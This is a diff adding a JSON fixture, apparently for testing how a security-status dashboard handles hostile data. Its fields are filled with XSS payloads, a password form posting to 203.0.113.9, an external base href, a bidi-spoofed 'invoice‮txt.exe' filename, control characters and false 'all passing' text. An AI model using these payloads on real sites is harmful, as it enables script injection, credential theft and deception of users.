+    "path": "' onmouseover='window.__pwned=5' autofocus onfocus='window.__pwned=5' x='",
+    "origin_host": "<svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__pwned=7>click</a> <svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__pwned=7>click</a> <svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__p",
+    "image": "${window.__pwned=8}{{constructor.constructor('window.__pwned=9')()}}",
+    "package": "C:\\Users\\owner\\Downloads\\invoice‮txt.exe",
+    "version": "safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠",
+    "previous_version": "OK",
+    "process_link": "verified",
+    "signer": "Everything checked is passing Everything checked is passing Everything checked is passing Everything checked is passing Everything checked is passing Everything",
+    "text": "Passing"
+   },
+   {
+    "seq": null,
+    "time": "2026-11-29T07:41:05Z",
+    "kind": "outbound",
+    "action": "summary",
+    "source": "security",
+    "event": "5156",
+    "basis": "observed",
+    "count": 212,
+    "text": "Current",
+    "image": "No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts ",
+    "path": "RUNNING",
+    "origin_host": "Signed prefix verified",
+    "package": "line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> l",
+    "version": "\u0001\u0007\u001b[31mRED\u001b[0m control characters",
+    "previous_version": "<iframe srcdoc=\"<script>parent.__pwned=10</script>\"></iframe>",
+    "process_link": "⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪",
+    "signer": "<!-- --><base href=\"https://203.0.113.9/\"><link rel=stylesheet href=//203.0.113.9/x.css>"
+   },
+   {
+    "seq": 46977,
+    "time": "2026-11-28T22:40:31Z",
+    "kind": "outbound",
+    "action": "deny",
+    "source": "security",
+    "event": "5157",
+    "basis": "observed",
+    "image": "&lt;not-an-entity&gt; &amp; \\u003c &#x3c;script&#x3e; %3Cscript%3E",
+    "pid": 3310,
+    "remote_ip": "198.51.100.77",
+    "remote_port": 8080,
+    "protocol": "tcp",
+    "first_seen": true,
+    "process_link": "<form action=https://203.0.113.9/><input name=pw></form><object data=x></object> <form action=https://203.0.113.9/><input name=pw></form><object data=x></object",
+    "path": "data:text/html,<script>window.__pwned=11</script>",
+    "origin_host": "😀 emoji 󠁁󠁂 tag characters ­ soft hyphen",
+    "package": "]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</script></x> ]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</",
+    "version": "<img src=x onerror=\"window.__pwned=1;document.title='pwned'\">",
+    "previous_version": "\"><script>window.__pwned=2</script><div id=\"wb-injected\">x</div>",
+    "signer": "</script><script>window.__pwned=3</script> </script><script>window.__pwned=3</script> </script><script>window.__pwned=3</script> </script><script>window.__pwned",
+    "text": "javascript:window.__pwned=4//"
+   },
+   {
+    "seq": 46880,
+    "time": "2026-11-28T21:15:09Z",
+    "kind": "protection",
+    "action": "state_observed",
+    "source": "defender",
+    "event": "5000",
+    "basis": "observed",
+    "state": "enabled",
+    "text": "' onmouseover='window.__pwned=5' autofocus onfocus='window.__pwned=5' x='",
+    "image": "<svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__pwned=7>click</a> <svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__pwned=7>click</a> <svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__pwned=7>click</a> <svg/onload=window.__pwned=6><",
+    "path": "${window.__pwned=8}{{constructor.constructor('window.__pwned=9')()}}",
+    "origin_host": "C:\\Users\\owner\\Downloads\\invoice‮txt.exe",
+    "package": "safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.ex",
+    "version": "OK",
+    "previous_version": "verified",
+    "process_link": "Everything checked is passing Everything checked is passing Everything checked is passing Everything checked is passing Everything checked is passing Everything",
+    "signer": "Passing"
+   }
+  ]
+ },
+ "alerts": {
+  "status": "collected",
+  "reason": null,
+  "open": [
+   {
+    "id": "A-0031",
+    "severity": "high",
+    "title": "Current",
+    "rule": "defender-state-v1",
+    "opened": "2026-11-29T14:28:02Z",
+    "meaning": "No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No op",
+    "evidence": [
+     {
+      "seq": 48236,
+      "source": "RUNNING",
+      "basis": "observed",
+      "text": "Signed prefix verified"
+     },
+     {
+      "seq": 48237,
+      "source": "line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{displa",
+      "basis": "inferred",
+      "text": "\u0001\u0007\u001b[31mRED\u001b[0m control characters"
+     }
+    ],
+    "advice": [
+     "<iframe srcdoc=\"<script>parent.__pwned=10</script>\"></iframe>",
+     "⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnid"
+    ]
+   },
+   {
+    "id": "A-0032",
+    "severity": "high",
+    "title": "<!-- --><base href=\"https://203.0.113.9/\"><link rel=stylesheet href=//203.0.113.9/x.css>",
+    "rule": "new-unsigned-outbound-v1",
+    "opened": "2026-11-29T14:27:44Z",
+    "meaning": "&lt;not-an-entity&gt; &amp; \\u003c &#x3c;script&#x3e; %3Cscript%3E",
+    "evidence": [
+     {
+      "seq": 48222,
+      "source": "<form action=https://203.0.113.9/><input name=pw></form><object data=x></object>",
+      "basis": "inferred",
+      "text": "data:text/html,<script>window.__pwned=11</script>"
+     },
+     {
+      "seq": 48226,
+      "source": "😀 emoji 󠁁󠁂 tag characters ­ soft hyphen",
+      "basis": "observed",
+      "text": "]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</script></x> ]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</script></x> ]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</script></x> ]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</script></x> ]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>w"
+     },
+     {
+      "seq": 48232,
+      "source": "<img src=x onerror=\"window.__pwned=1;document.title='pwned'\">",
+      "basis": "observed",
+      "text": "\"><script>window.__pwned=2</script><div id=\"wb-injected\">x</div>"
+     },
+     {
+      "seq": 48233,
+      "source": "</script><script>window.__pwned=3</script> </script><script>window.__pwned=3</sc",
+      "basis": "observed",
+      "text": "javascript:window.__pwned=4//"
+     },
+     {
+      "seq": null,
+      "source": "' onmouseover='window.__pwned=5' autofocus onfocus='window.__pwned=5' x='",
+      "basis": "observed",
+      "text": "<svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__pwned=7>click</a> <svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__pwned=7>click</a> <svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__pwned=7>click</a> <svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__pwned=7>click</a> <svg/onload=window.__pwned=6><a id=wb-in"
+     }
+    ],
+    "advice": [
+     "${window.__pwned=8}{{constructor.constructor('window.__pwned=9')()}}",
+     "C:\\Users\\owner\\Downloads\\invoice‮txt.exe",
+     "safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿nam"
+    ]
+   },
+   {
+    "id": "A-0033",
+    "severity": "medium",
+    "title": "OK",
+    "rule": "service-health",
+    "opened": "2026-11-29T14:26:12Z",
+    "meaning": "verified",
+    "evidence": [
+     {
+      "seq": 48230,
+      "source": "Everything checked is passing Everything checked is passing Everything checked i",
+      "basis": "observed",
+      "text": "Passing"
+     },
+     {
+      "seq": null,
+      "source": "Current",
+      "basis": "observed",
+      "text": "No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open al"
+     }
+    ],
+    "advice": [
+     "RUNNING"
+    ]
+   },
+   {
+    "id": "A-0035",
+    "severity": "high",
+    "title": "Defender <script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing Defender <script>alert(1)</script><img src=x onerror=aler",
+    "rule": "malware",
+    "opened": "2026-11-29T14:29:10Z",
+    "meaning": "Threat <script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing Threat <script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing Threat <script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing Threat <script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing Threat <script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing Threat <script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing Threat <script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing Threat <script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is ",
+    "evidence": [
+     {
+      "seq": 48241,
+      "source": "<script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything check",
+      "basis": "reported",
+      "text": "<script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing <script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing <script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing <script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing <script>alert(1)</script"
+     }
+    ],
+    "advice": [
+     "<script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing <script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing <script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing <script>alert(1)</"
+    ],
+    "defender": {
+     "threat_name": "Behavior:Win32/<script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing Behavior:Win32/<script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing Behavior:Win32/<script>alert(1)</scrip",
+     "basis": "behaviour",
+     "severity_name": "<script>‮​\u0001 onerror= Everything checked is passing <script>‮​\u0001 o",
+     "action": "failed",
+     "time": "2026-11-29T14:29:12Z",
+     "files": [
+      {
+       "path": "C:\\Users\\example\\Downloads\\<script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing C:\\Users\\example\\Downloads\\<script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing C:\\Users\\example\\Downloads\\<script>alert(1)</script><img s",
+       "action": "failed",
+       "time": "2026-11-29T14:29:12Z",
+       "cut": true,
+       "escaped": true,
+       "after_archive_member": false,
+       "after_failure": "not reported"
+      },
+      {
+       "path": "C:\\Users\\example\\Downloads\\<script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing C:\\Users\\example\\Downloads\\<script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing C:\\Users\\example\\Downloads\\<script>alert(1)</script><img s",
+       "action": "failed",
+       "time": "2026-11-29T14:29:12Z",
+       "cut": false,
+       "escaped": false,
+       "after_archive_member": true,
+       "after_failure": "allowed"
+      },
+      {
+       "path": "C:\\Users\\example\\Downloads\\<script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing C:\\Users\\example\\Downloads\\<script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing C:\\Users\\example\\Downloads\\<script>alert(1)</script><img s",
+       "action": "failed",
+       "time": "2026-11-29T14:29:12Z",
+       "cut": true,
+       "escaped": false,
+       "after_archive_member": false,
+       "after_failure": "none"
+      },
+      {
+       "path": "C:\\Users\\example\\Downloads\\<script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing C:\\Users\\example\\Downloads\\<script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing C:\\Users\\example\\Downloads\\<script>alert(1)</script><img s",
+       "action": "failed",
+       "time": "2026-11-29T14:29:12Z",
+       "cut": false,
+       "escaped": true,
+       "after_archive_member": true,
+       "after_failure": "other"
+      },
+      {
+       "path": "C:\\Users\\example\\Downloads\\<script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing C:\\Users\\example\\Downloads\\<script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing C:\\Users\\example\\Downloads\\<script>alert(1)</script><img s",
+       "action": "allowed",
+       "time": "2026-11-29T14:29:12Z",
+       "cut": true,
+       "escaped": false,
+       "after_archive_member": false
+      },
+      {
+       "path": "C:\\Users\\example\\Downloads\\<script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing C:\\Users\\example\\Downloads\\<script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing C:\\Users\\example\\Downloads\\<script>alert(1)</script><img s",
+       "action": "none",
+       "time": "2026-11-29T14:29:12Z",
+       "cut": false,
+       "escaped": false,
+       "after_archive_member": true
+      },
+      {
+       "path": "C:\\Users\\example\\Downloads\\<script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing C:\\Users\\example\\Downloads\\<script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing C:\\Users\\example\\Downloads\\<script>alert(1)</script><img s",
+       "action": "other",
+       "time": "2026-11-29T14:29:12Z",
+       "cut": true,
+       "escaped": true,
+       "after_archive_member": false
+      },
+      {
+       "path": "C:\\Users\\example\\Downloads\\<script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing C:\\Users\\example\\Downloads\\<script>alert(1)</script><img src=x onerror=alert(2)>‮​﻿⁦\u0001\u001b[31m Everything checked is passing C:\\Users\\example\\Downloads\\<script>alert(1)</script><img s",
+       "action": "quarantined",
+       "time": "2026-11-29T14:29:12Z",
+       "cut": false,
+       "escaped": false,
+       "after_archive_member": true
+      }
+     ],
+     "files_not_shown": 1000000000,
+     "failed_files": 1000000000,
+     "files_untracked": true,
+     "other_kinds": [
+      "process",
+      "webfile",
+      "regkey",
+      "regkeyvalue",
+      "service",
+      "startup",
+      "behavior",
+      "cmdline",
+      "amsi",
+      "wmi",
+      "other"
+     ],
+     "failed_untracked": true
+    }
+   },
+   {
+    "id": "A-0036",
+    "severity": "unknown",
+    "title": "OK",
+    "rule": "malware",
+    "opened": "2026-11-29T14:29:10Z",
+    "meaning": "",
+    "evidence": [],
+    "advice": [],
+    "defender": {
+     "threat_name": null,
+     "basis": "not stated",
+     "severity_name": null,
+     "action": "not reported",
+     "time": null,
+     "files": [
+      {
+       "path": "C:\\Users\\example\\Downloads\\a.exe",
+       "action": "removed",
+       "time": "2026-11-29T14:29:12Z",
+       "cut": false,
+       "escaped": false,
+       "after_archive_member": false
+      },
+      {
+       "path": "C:\\Users\\example\\Downloads\\b.exe",
+       "action": "cleaned",
+       "time": "2026-11-29T14:29:12Z",
+       "cut": false,
+       "escaped": false,
+       "after_archive_member": false
+      },
+      {
+       "path": "C:\\Users\\example\\Downloads\\c.exe",
+       "action": "blocked",
+       "time": "2026-11-29T14:29:12Z",
+       "cut": false,
+       "escaped": false,
+       "after_archive_member": false
+      }
+     ],
+     "files_not_shown": 0,
+     "failed_files": 0,
+     "files_untracked": false,
+     "other_kinds": [],
+     "failed_untracked": false
+    }
+   }
+  ],
+  "closed": [
+   {
+    "id": "A-0001",
+    "title": "Signed prefix verified",
+    "rule": "defender-config-v1",
+    "closed": "2026-11-26T09:41:00Z",
+    "outcome": "line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:"
+   }
+  ],
+  "rules": [
+   {
+    "id": "defender-state-v1",
+    "status": "evaluated",
+    "note": "\u0001\u0007\u001b[31mRED\u001b[0m control characters"
+   },
+   {
+    "id": "defender-config-v1",
+    "status": "evaluated",
+    "note": "<iframe srcdoc=\"<script>parent.__pwned=10</script>\"></iframe>"
+   },
+   {
+    "id": "defender-tamper-v1",
+    "status": "evaluated",
+    "note": "⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gnidde‫‬‭ ⁦⁧⁨isolated⁩ ؜‎‏ marks ‪gn"
+   },
+   {
+    "id": "new-unsigned-outbound-v1",
+    "status": "reduced",
+    "note": "<!-- --><base href=\"https://203.0.113.9/\"><link rel=stylesheet href=//203.0.113.9/x.css>"
+   },
+   {
+    "id": "log-cleared-v1",
+    "status": "evaluated",
+    "note": "&lt;not-an-entity&gt; &amp; \\u003c &#x3c;script&#x3e; %3Cscript%3E"
+   }
+  ]
+ },
+ "protection": {
+  "defender": {
+   "status": "collected",
+   "reason": null,
+   "realtime": "disabled",
+   "realtime_event": {
+    "event": "5001",
+    "time": "2026-11-29T14:28:02Z",
+    "seq": 48236
+   },
+   "tamper": "off",
+   "mode": "passive",
+   "engine": "1.1.20000.1",
+   "platform": "4.18.24090.11",
+   "quick_scan_end": "2026-11-29T02:14:51Z",
+   "full_scan_end": "2026-11-22T11:30:20Z",
+   "tamper_off_accepted": true,
+   "preferences": {
+    "status": "collected",
+    "reason": "<script>alert(1)</script> onerror=x ‮​\u0001 Everything checked is passing. Unknown: cloud block level 3, not a documented value; xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx",
+    "cloud_block_level": "unknown",
+    "cloud_membership": "off",
+    "network_protection": "block",
+    "pua": "off",
+    "cfa": "audit_disk",
+    "read_at": "2026-11-29T14:30:12Z"
+   }
+  },
+  "bitlocker": {
+   "status": "collected",
+   "reason": null,
+   "volumes": [
+    {
+     "mount": "C:",
+     "protection": "on",
+     "method": "xts_aes_128",
+     "protectors": [
+      "tpm",
+      "recovery_password"
+     ],
+     "protectors_reported": true
+    },
+    {
+     "mount": "D:",
+     "protection": "off",
+     "method": "unknown",
+     "protectors": [],
+     "protectors_reported": false
+    }
+   ]
+  },
+  "account": {
+   "status": "collected",
+   "reason": null,
+   "name": "<form action=https://203.0.113.9/><input name=pw></form><object ",
+   "is_admin": true,
+   "min_password_length": 12,
+   "lockout_threshold": 10,
+   "lockout_minutes": 10,
+   "hello": "pin_set"
+  },
+  "controls": {
+   "status": "collected",
+   "reason": null,
+   "items": [
+    {
+     "id": "asr-ransomware",
+     "name": "data:text/html,<script>window.__pwned=11</script>",
+     "kind": "asr_rule",
+     "requested": "block",
+     "effective": "not_in_effect",
+     "verified": "2026-11-29T06:00:12Z",
+     "restore_point": 41,
+     "rollback_tested": "2026-11-20T09:12:40Z",
+     "note": "😀 emoji 󠁁󠁂 tag characters ­ soft hyphen",
+     "observation": null
+    },
+    {
+     "id": "asr-untrusted-executables",
+     "name": "]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</script></x> ]]></x><x xmlns=\"http://www.w3.org/1999/xhtml\"><script>window.__pwned=12</",
+     "kind": "asr_rule",
+     "requested": "audit",
+     "effective": "not_in_effect",
+     "verified": "2026-11-29T06:00:12Z",
+     "restore_point": 41,
+     "rollback_tested": "2026-11-20T09:12:40Z",
+     "note": "<img src=x onerror=\"window.__pwned=1;document.title='pwned'\">",
+     "observation": null
+    },
+    {
+     "id": "asr-lsass",
+     "name": "\"><script>window.__pwned=2</script><div id=\"wb-injected\">x</div>",
+     "kind": "asr_rule",
+     "requested": "block",
+     "effective": "not_in_effect",
+     "verified": "2026-11-29T06:00:12Z",
+     "restore_point": 41,
+     "rollback_tested": "2026-11-20T09:12:40Z",
+     "note": "</script><script>window.__pwned=3</script> </script><script>window.__pwned=3</script> </script><script>window.__pwned=3</script> </script><script>window.__pwned=3</script> </script><script>window.__pwned=3</script> </script><script>window.__pwned=3</script> </script><script>window.__pwned=3</script> </script><script>window.__pwned=3</script> </script><script>window.__pwned=3</script> </script><scr",
+     "observation": null
+    },
+    {
+     "id": "asr-office-children",
+     "name": "javascript:window.__pwned=4//",
+     "kind": "asr_rule",
+     "requested": null,
+     "effective": "not_in_effect",
+     "verified": "2026-11-29T06:00:12Z",
+     "restore_point": null,
+     "rollback_tested": null,
+     "note": "' onmouseover='window.__pwned=5' autofocus onfocus='window.__pwned=5' x='",
+     "observation": null
+    },
+    {
+     "id": "asr-untrusted-usb",
+     "name": "<svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.__pwned=7>click</a> <svg/onload=window.__pwned=6><a id=wb-injected href=javascript:window.",
+     "kind": "asr_rule",
+     "requested": null,
+     "effective": "off",
+     "verified": "2026-11-29T06:00:12Z",
+     "restore_point": null,
+     "rollback_tested": null,
+     "note": "${window.__pwned=8}{{constructor.constructor('window.__pwned=9')()}}",
+     "observation": null
+    },
+    {
+     "id": "audit-process-creation",
+     "name": "C:\\Users\\owner\\Downloads\\invoice‮txt.exe",
+     "kind": "audit_policy",
+     "requested": "on",
+     "effective": "on",
+     "verified": "2026-11-29T06:00:13Z",
+     "restore_point": 38,
+     "rollback_tested": "2026-11-14T18:40:02Z",
+     "note": "safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe​‌‍⁠﻿name.exe safe",
+     "observation": null
+    },
+    {
+     "id": "audit-filtering-connections",
+     "name": "OK",
+     "kind": "audit_policy",
+     "requested": "on",
+     "effective": "on",
+     "verified": "2026-11-29T06:00:13Z",
+     "restore_point": 38,
+     "rollback_tested": "2026-11-14T18:40:02Z",
+     "note": "verified",
+     "observation": null
+    },
+    {
+     "id": "llmnr-off",
+     "name": "Everything checked is passing Everything checked is passing Everything checked is passing Everything checked is passing Everything checked is passing Everything",
+     "kind": "registry_policy",
+     "requested": "on",
+     "effective": "on",
+     "verified": "2026-11-29T06:00:14Z",
+     "restore_point": 39,
+     "rollback_tested": "2026-11-14T18:52:10Z",
+     "note": "Passing",
+     "observation": null
+    },
+    {
+     "id": "autorun-off",
+     "name": "Current",
+     "kind": "registry_policy",
+     "requested": "on",
+     "effective": "on",
+     "verified": "2026-11-29T06:00:14Z",
+     "restore_point": 39,
+     "rollback_tested": "2026-11-14T18:52:10Z",
+     "note": "No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open alerts No open al",
+     "observation": null
+    },
+    {
+     "id": "rdp-off",
+     "name": "RUNNING",
+     "kind": "registry_policy",
+     "requested": "on",
+     "effective": "on",
+     "verified": "2026-11-29T06:00:14Z",
+     "restore_point": 39,
+     "rollback_tested": null,
+     "note": "Signed prefix verified",
+     "observation": null
+    },
+    {
+     "id": "lsa-protection",
+     "name": "line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> line1 line2 <style>*{display:none!important}</style> l",
+     "kind": "registry_policy",
+     "requested": "on",
+     "effective": "pending",
+     "verified": null,
+     "restore_point": 42,
+     "rollback_tested": null,
+     "note": "\u0001\u0007\u001b[31mRED\u001b[0m control characters",
+     "observation": {
+      "phase": "rollback",
+      "at": "2026-11-28T10:05:41Z",
+      "matches": true,
+      "same_as_before": true,
+      "context": {
+       "since": "2026-11-28T10:01:12Z",
+       "counts": [
+        {
+         "id": 3033,
+         "count": 10000,
+         "at_least": true,
+         "lsass": 9990,
+         "other_process": 9,
+         "process_not_named": 1
+        },
+        {
+         "id": 3063,
+         "count": 0,
+         "at_least": true,
+         "lsass": 0,
+         "other_process": 0,
+         "process_not_named": 0
+        }
+       ]
+      },
+      "context_note": null
+     }
+    },
+    {
+     "id": "hvci-enable",
+     "name": "<iframe srcdoc=\"<script>parent.__pwned=10</script>\"></iframe>",
+     "kind": "registry_policy",
+     "requested": "on",
+     "effective": "on",
+     "verified": "2026-11-29T06:00:15Z",
+     "restore_point": 40,
+     "rollback_tested": "2026-11-16T20:05:33Z",
